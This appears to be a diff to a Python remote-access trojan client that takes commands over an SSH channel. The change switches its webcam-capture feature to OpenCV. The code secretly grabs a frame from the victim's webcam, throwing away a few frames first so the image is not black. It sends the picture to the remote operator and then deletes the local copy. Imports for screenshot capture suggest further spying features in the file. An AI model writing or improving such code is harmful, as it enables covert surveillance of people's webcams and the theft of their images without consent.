@@ -1,4 +1,5 @@
 #!/usr/bin/env python3
+import cv2
 import datetime
 import socket
 import os
@@ -8,7 +9,6 @@ import subprocess
 import shutil
 import paramiko
 import getpass
-import imageio.v3 as iio
 from pathlib import Path
 from PIL import ImageGrab
 from paramiko import channel
@@ -288,19 +288,25 @@ def start_client() -> None:
                     file_name = f'web_screenshot_{time_str}.png'
                     file_path = current_dir / file_name
 
-                    try:
-                        frame = iio.imread('<video0>', index=0)
+                    webcam = cv2.VideoCapture(0)
 
-                        iio.imwrite(str(file_path), frame)
-                        cmd_result = f'Web screenshot {file_path} successfully shot.'.encode('utf-8')
+                    #some empty triggers to avoid a black screen
+                    for _ in range(5):
+                        webcam.read()
+
+                    ret, frame = webcam.read()
+                    webcam.release()
+
+                    if ret:
+                        cv2.imwrite(str(file_path), frame)
+                        cmd_result = f'Web screenshot {file_name} successfully shot.'.encode('utf-8')
 
                         chan.sendall(f'{len(cmd_result)}\n'.encode('utf-8'))
                         chan.sendall(cmd_result)
 
                         download(file_name, file_path, chan)
                         file_path.unlink(missing_ok=True)
-
-                    except Exception as e:
+                    else:
                         cmd_result = f'Failed to shot a web screenshot. Perhaps, user does not have a webcam.'.encode('utf-8')
 
                         chan.sendall(f'{len(cmd_result)}\n'.encode('utf-8'))
